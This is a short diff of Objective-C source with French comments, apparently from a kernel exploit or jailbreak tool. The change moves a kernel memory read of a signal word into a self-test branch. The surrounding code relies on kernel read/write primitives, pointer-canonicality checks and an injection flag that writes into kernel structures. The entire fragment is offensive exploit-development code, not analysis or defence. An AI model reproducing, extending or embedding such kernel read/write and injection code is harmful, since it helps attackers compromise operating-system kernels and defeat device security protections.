@@ -2806,6 +2806,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     pCatch = (uint32_t)(w550 & 0xffffffffULL);
                     pSiglist = (uint32_t)((w550 >> 32) & 0xffffffffULL);
                 }
+                // lire sigWord ici (avant les ecritures CHAMPS)
+                if (canInject) {
+                    sR(bU + 0xf0, &sigWord, 8);
+                    s42++;
+                }
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_SELFTEST_SKIP sig=%d catch=%#x ops=%d",
                     sig, pCatch, s42]];
@@ -3024,11 +3029,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             int total = nq * nCopies;
             int wP = 0, wS = -1, wA = -1;
             if (canInject) {
-                // v254 : en selftest, on n'a pas lu sigWord — une seule lecture ici
-                if (trampSelftest) {
-                    sR(bU + 0xf0, &sigWord, 8);
-                    s42++;
-                }
+                // v255 : sigWord deja lu dans S42_SELFTEST_SKIP
                 krw_transport_quiesce(3000);
                 for (int k = 0; k < total; k++) {
                     if (sWb(bSaved + 0x98 + (uint64_t)k * 8,
